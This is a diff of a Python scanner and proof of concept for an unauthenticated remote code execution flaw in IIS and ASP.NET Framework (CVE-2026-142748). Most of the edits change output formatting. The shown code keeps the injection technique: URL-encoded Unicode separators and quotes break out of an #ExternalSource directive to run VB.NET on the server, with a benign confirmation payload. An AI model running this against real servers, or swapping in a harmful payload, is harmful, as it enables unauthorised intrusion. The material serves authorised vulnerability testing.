@@ -36,22 +36,15 @@ LS = "%E2%80%A8"  # U+2028 line separator: ends the #ExternalSource line
 LQ = "%E2%80%9C"  # U+201C open VB.NET string literal, legal in Windows file names
 RQ = "%E2%80%9D"  # U+201D close VB.NET string literal, legal in Windows file names
 
-# The marker is written in two halves, so a server that only echoes the request
-# URL in an error page can never produce it.
 _WRITE_MARK = (
     "Write(" + LQ + "NEMESIIS-R" + RQ + ")",
     "Write(" + LQ + "CE:" + RQ + ")",
 )
 _WRITE_HOST = ("Write(System.Environment.MachineName)",)
-
-# A second channel: the nonce in a response header, for sites and proxies that
-# rewrite the body. The nonce is chosen by this script and appears in the URL, so
-# the header is matched by name and by exact value.
 _HEADER = "X-NemesIIS"
 
-# VB.NET lines, U+2028-separated, that replace the #ExternalSource file name.
 _UNIVERSAL_BODY = (
-    ":" + RQ + ",1)",  # closes #ExternalSource("...",1)
+    ":" + RQ + ",1)",
     "%23If%20P=0",
     "End%20Sub",
     "Shared%20Sub%20New",
@@ -117,22 +110,22 @@ WINSXS_DIRS = (
 
 
 # --- output helpers ----------------------------------------------------------
-# ANSI escape codes only; no third-party deps.
-# Auto-disabled when stdout is not a tty (file redirect, CI, etc.)
+# All colour calls are deferred to print time so isatty() is always live.
 def _c(*codes):
     if sys.stdout.isatty():
         return "\033[" + ";".join(str(x) for x in codes) + "m"
     return ""
 
-def _red(s):    return _c(31)      + s + _c(0)
-def _green(s):  return _c(32)      + s + _c(0)
-def _yellow(s): return _c(33)      + s + _c(0)
-def _cyan(s):   return _c(36)      + s + _c(0)
-def _bold(s):   return _c(1)       + s + _c(0)
-def _dim(s):    return _c(2)       + s + _c(0)
+def _red(s):    return _c(31)  + s + _c(0)
+def _green(s):  return _c(32)  + s + _c(0)
+def _yellow(s): return _c(33)  + s + _c(0)
+def _cyan(s):   return _c(36)  + s + _c(0)
+def _bold(s):   return _c(1)   + s + _c(0)
+def _dim(s):    return _c(2)   + s + _c(0)
 
-SEP  = _dim("  " + "─" * 56)
-SEP2 = _c(31) + "  " + "═" * 56 + _c(0)
+# Plain ASCII separators so no Unicode encoding issues cross platforms.
+_SEP_THIN  = "  " + "-" * 56
+_SEP_THICK = "  " + "=" * 56
 
 BANNER = r"""
  _   _                           ___ ___ ____
@@ -144,54 +137,50 @@ BANNER = r"""
 
 def _print_banner():
     print(_cyan(BANNER))
-    print("  " + _cyan("CVE-2026-142748") + "  │  " + _bold("By August Vansickle"))
-    print(_dim("  Unauthenticated RCE  ·  IIS + ASP.NET Framework"))
+    print("  " + _cyan("CVE-2026-142748") + "  |  " + _bold("By August Vansickle"))
+    print(_dim("  Unauthenticated RCE  |  IIS + ASP.NET Framework"))
     print(_dim("  Authorized testing only"))
-    print(SEP)
+    print(_dim(_SEP_THIN))
     print()
 
 def _info(label, value):
-    print(_dim("  ·  ") + _dim(label.ljust(10)) + _bold(value))
+    print(_dim("  >>  ") + _dim(label.ljust(10)) + _bold(value))
 
 def _probe(i, total, name):
-    idx   = _dim("[%d/%d]" % (i, total))
-    short = (name[:55] + "…") if len(name) > 55 else name
-    print("  " + idx + " " + _dim(short))
+    short = (name[:55] + "...") if len(name) > 55 else name
+    print(_dim("  [%d/%d]  %s" % (i, total, short)))
 
 def _warn(msg):
-    print(_yellow("  [!] ") + msg)
-
-def _ok(msg):
-    print(_green("  [+] ") + msg)
+    print(_yellow("  [!]  ") + msg)
 
 def _err(msg):
-    print(_red("  [x] ") + msg)
+    print(_red("  [x]  ") + msg)
 
-def _print_vulnerable(hostname=None, header=None, component=None, dots=None):
+def _print_vulnerable(hostname=None, header=None, component=None):
     print()
-    print(SEP2)
-    print(_red("  ██ ") + _bold("CONFIRMED VULNERABLE") + _dim("  ──  CVE-2026-142748"))
-    print(SEP2)
+    print(_red(_SEP_THICK))
+    print(_red("  >>  ") + _bold("CONFIRMED VULNERABLE") + _dim("  --  CVE-2026-142748"))
+    print(_red(_SEP_THICK))
     if hostname:
-        print(_red("  ██ ") + "  Hostname  : " + _bold(hostname))
+        print(_red("  >>  ") + "  Hostname  : " + _bold(hostname))
     if header:
-        print(_red("  ██ ") + "  Header    : " + _bold("X-NemesIIS: " + header))
+        print(_red("  >>  ") + "  Header    : " + _bold("X-NemesIIS: " + header))
     if component:
-        print(_red("  ██ ") + "  Component : " + _dim(component))
-    print(SEP2)
+        print(_red("  >>  ") + "  Component : " + _dim(component))
+    print(_red(_SEP_THICK))
     print()
 
 def _print_unconfirmed(attempts, version=None):
     print()
-    print(_yellow("  " + "─" * 56))
-    print(_yellow("  ??  ") + _bold("NOT CONFIRMED") + _dim("  ──  no marker returned"))
-    print(_yellow("  " + "─" * 56))
-    print(_yellow("  ??  ") + "Probes : " + str(attempts))
+    print(_yellow(_SEP_THIN))
+    print(_yellow("  ??  ") + _bold("NOT CONFIRMED") + _dim("  --  no marker returned"))
+    print(_yellow(_SEP_THIN))
+    print(_yellow("  ??  ") + "Probes attempted : " + str(attempts))
     if version:
-        print(_yellow("  ??  ") + "ASP.NET: " + version)
+        print(_yellow("  ??  ") + "ASP.NET version  : " + version)
     print(_dim("  NOT proof of patched. Confirm with an authenticated"))
     print(_dim("  System.Web.dll version check."))
-    print(_yellow("  " + "─" * 56))
+    print(_yellow(_SEP_THIN))
     print()
 
 
@@ -296,16 +285,15 @@ def describe_build(version):
     elif parts[:2] == (4, 7):
         line = "4.7"
     elif parts[:2] == (4, 6):
-        return text + " (4.6 line — check installed updates manually)"
+        return text + " (4.6 line - check installed updates manually)"
     else:
-        return text + " (unclassified — affected range is 4.6.2–4.8.1)"
+        return text + " (unclassified - affected range is 4.6.2-4.8.1)"
     if parts >= FIXED_BUILDS[line]:
-        return text + " (" + line + " — Dec 2026 patch INSTALLED)"
-    return text + " (" + line + " — Dec 2026 patch NOT installed)"
+        return text + " (" + line + " - Dec 2026 patch INSTALLED)"
+    return text + " (" + line + " - Dec 2026 patch NOT installed)"
 
 
 def attempt(host, port, tls, request, timeout, insecure, verbose, nonce=None):
-    """Send the request; return a result dict."""
     response = send(host, port, tls, request, timeout, insecure)
     head, _, body = response.partition(b"\r\n\r\n")
     status_line = head.split(b"\r\n", 1)[0].decode("latin-1") if head else "NO RESPONSE"
@@ -323,13 +311,12 @@ def attempt(host, port, tls, request, timeout, insecure, verbose, nonce=None):
     if nonce and re.search(rb"(?im)^x-nemesiis:[ \t]*" + nonce.encode("ascii") + rb"[ \t]*\r?$", head):
         header_val = nonce
     return {
-        "hit":          bool(hostname or header_val),
-        "status":       code,
-        "hostname":     hostname,
-        "header":       header_val,
-        "sender400":    who_sent_400(body) if code == "400" else None,
-        "status_line":  status_line,
-        "elapsed":      0.0,
+        "hit":       bool(hostname or header_val),
+        "status":    code,
+        "hostname":  hostname,
+        "header":    header_val,
+        "sender400": who_sent_400(body) if code == "400" else None,
+        "elapsed":   0.0,
     }
 
 
@@ -367,10 +354,10 @@ def main():
     nonce = args.nonce or uuid.uuid4().hex[:8]
     dirs  = args.winsxs or WINSXS_DIRS
 
-    _info("Target",   args.target)
-    _info("Nonce",    nonce)
-    _info("Corpus",   "%d component(s)" % len(dirs))
-    print(SEP)
+    _info("Target",  args.target)
+    _info("Nonce",   nonce)
+    _info("Corpus",  "%d component(s)" % len(dirs))
+    print(_dim(_SEP_THIN))
     print()
 
     vulnerable    = False
@@ -415,21 +402,21 @@ def main():
         if code == "400":
             rejects += 1
             sender = result["sender400"]
-            _warn("HTTP 400" + ("  —  " + sender if sender else ""))
+            _warn("HTTP 400" + ("  --  " + sender if sender else ""))
         elif code == "403":
             forbidden += 1
-            _warn("HTTP 403  —  request blocked")
+            _warn("HTTP 403  --  request blocked")
         elif code == "500" and elapsed >= 0.25:
-            _warn("HTTP 500 after %.1fs  —  compiled but VB did not run "
+            _warn("HTTP 500 after %.1fs  --  compiled but VB did not run "
                   "(C# defaultLanguage?)" % elapsed)
         else:
             print(_dim("       HTTP %s" % (code or "???")))
 
         if rejects >= 2:
-            _warn("Two consecutive 400s — stopping (URL shape rejected regardless of component)")
+            _warn("Two consecutive 400s -- stopping")
             break
         if forbidden >= 3:
-            _warn("Three consecutive 403s — stopping (filter blocking URL shape)")
+            _warn("Three consecutive 403s -- stopping")
             break
 
     print()
